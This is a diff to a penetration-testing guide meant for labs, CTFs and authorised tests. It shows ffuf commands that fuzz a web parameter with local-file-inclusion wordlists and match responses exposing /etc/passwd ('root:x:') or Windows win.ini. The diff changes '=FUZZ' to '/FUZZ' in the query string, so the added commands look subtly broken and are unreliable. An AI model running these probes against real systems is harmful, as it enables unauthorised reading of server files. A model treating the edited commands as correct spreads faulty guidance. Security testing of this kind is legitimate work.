@@ -12,8 +12,8 @@ For labs, CTFs and authorised penetration tests only.
 ## Step 1: find a way in
 
 ```bash
-ffuf -u 'http://<host>/<page>?<param>=FUZZ' -w lfi-linux-full.txt -c -mr 'root:x:|cm9vdDp4'
-ffuf -u 'http://<host>/<page>?<param>=FUZZ' -w lfi-windows.txt -c -mr '\[fonts\]'
+ffuf -u 'http://<host>/<page>?<param>/FUZZ' -w lfi-linux-full.txt -c -mr 'root:x:|cm9vdDp4'
+ffuf -u 'http://<host>/<page>?<param>/FUZZ' -w lfi-windows.txt -c -mr '\[fonts\]'
 ```
 
 No hits? Put the folder from the site's normal link in front of `FUZZ`:
